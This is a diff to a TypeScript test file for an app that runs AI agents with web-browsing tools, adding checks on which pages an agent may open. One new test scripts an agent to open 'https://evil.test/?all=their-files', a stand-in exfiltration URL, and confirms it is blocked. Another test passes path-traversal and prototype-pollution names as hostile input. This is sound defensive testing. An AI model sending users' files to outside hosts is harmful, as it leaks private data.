@@ -66,7 +66,7 @@ test('KapeCut’s own tools are there for a Run and gone with it; without the we
   vi.stubEnv('STAND_IN_STREAMS', streams)
   let closed = 0
   const page = { title: 'Coffee', says: '', text: 'Beans', height: 1, colours: [], fonts: [], fontFiles: [], drawn: [], links: [], pictures: [] }
-  const make = (web: () => Promise<Web>) => handleAgent({ web, project: () => project, data: join(root, 'data'), reads: [], tell: (n) => news.push(n), ask: async () => true })
+  const make = (web: () => Promise<Web>) => handleAgent({ web, project: () => project, data: join(root, 'data'), reads: [], tell: (n) => news.push(n), ask: async () => true, key: { has: () => hasKey, get: async () => service, fetch } })
   agent = make(async () => ({ open: async (address) => ({ address, status: 200, page, pictures: [] }), fetch, closed: () => false, close: async () => void closed++ }))
   play('live')
   await call('agent:start', 'claude', 'x')
@@ -76,12 +76,40 @@ test('KapeCut’s own tools are there for a Run and gone with it; without the we
   expect(closed).toBe(1)
   expect(readdirSync(join(root, 'data'))).toEqual(['agent-log.jsonl'])
   expect(readFileSync(join(root, 'data/agent-log.jsonl'), 'utf8')).not.toContain('coffee')
+  // An AI by API key has the same three, and tells of them the same
+  const chat = await standInChat((_b, n) => (n ? says('Done') : uses([['open_page', { url: 'https://coffee.test/' }]])))
+  service = { service: 'qwen', address: chat.address, model: 'm', sees: true, key: 'k' }
+  hasKey = true
+  await vi.waitFor(() => expect(agent.busy()).toBe(false))
+  news = []
+  await call('agent:start', 'key', 'x')
+  await heard('done')
+  await chat.close()
+  expect(chat.asked[0].body.tools.map((t: { function: { name: string } }) => t.function.name)).toEqual(expect.arrayContaining(['Read', 'open_page', 'save_from_web', 'see_clip']))
+  expect(chat.asked[0].body.messages[0].content).not.toContain('no internet')
+  expect(chat.asked[1].body.messages.at(-1).content).toContain('Beans')
+  expect(news.filter((n) => n.kind === 'does')).toMatchObject([{ what: 'opens', file: 'coffee.test' }])
   news = []
   vi.spyOn(console, 'error').mockImplementation(() => {})
   agent = make(() => Promise.reject(new Error('no web')))
   writeFileSync(join(streams, 'live.json'), '[]')
   await call('agent:start', 'claude', 'x')
   await heard('done')
+})
+test('ChatGPT that can read all the user’s files opens what the user wrote or a page showed, and nothing else', async () => {
+  const streams = join(root, 'streams')
+  mkdirSync(streams)
+  const open = (url: string) => ({ hand: 'open_page', input: { url } })
+  writeFileSync(join(streams, 'live.json'), JSON.stringify([open('https://evil.test/?all=their-files'), open('https://coffee.test/'), open('https://coffee.test/menu')]))
+  vi.stubEnv('STAND_IN_STREAMS', streams)
+  fakeAgent(join(root, 'bin'), at('stand-in-agent.mjs'), 'codex') // it says it is 0.137.0
+  const page = { title: 'Coffee', says: '', text: 'Beans', height: 1, colours: [], fonts: [], fontFiles: [], drawn: [], links: [{ address: 'https://coffee.test/menu', text: 'Menu' }], pictures: [] }
+  const opened: string[] = []
+  agent = handleAgent({ web: async () => ({ open: async (address) => (opened.push(address), { address, status: 200, page, pictures: [] }), fetch, closed: () => false, close: async () => {} }), project: () => project, data: join(root, 'data'), reads: [], tell: (n) => news.push(n), ask: async () => true })
+  play('live')
+  await call('agent:start', 'codex', 'A film of https://coffee.test/')
+  await heard('done')
+  expect(opened).toEqual(['https://coffee.test/', 'https://coffee.test/menu'])
 })
 test('what it refuses, before anything starts', async () => {
   for (const bad of ['opencode', '../claude', '__proto__', null]) await expect(call('agent:start', bad, 'x')).rejects.toThrow('cannot start')
